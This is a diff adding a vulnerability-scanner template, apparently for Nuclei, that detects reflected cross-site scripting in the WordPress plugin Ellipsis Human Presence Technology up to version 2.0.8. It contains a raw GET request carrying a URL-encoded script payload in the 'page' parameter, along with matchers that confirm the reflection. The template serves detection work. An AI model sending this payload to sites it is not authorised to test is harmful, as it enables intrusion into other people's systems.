@@ -1,0 +1,36 @@
+id: wp-ellipsis-xss
+info:
+  name: Ellipsis Human Presence Technology <= 2.0.8 - Cross Site Scripting
+  severity: medium
+  tags:
+  - wpscan
+  - packetstorm
+  - wordpress
+  - wp-plugin
+  - ellipsis-human-presence-technology
+  - xss
+  - vuln
+requests:
+- raw:
+  - 'GET /wp-content/plugins/ellipsis-human-presence-technology/inc/protected-forms-table.php?&page=%22%20%3E%3Cscript%3Ealert(document.location)%3C/script%3E
+    HTTP/1.1
+
+    Host: {{Hostname}}
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - <script>alert(document.location)</script>
+    - <form id="protected-forms-table"
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/html
+fingerprint:
+  technologies:
+  - wordpress
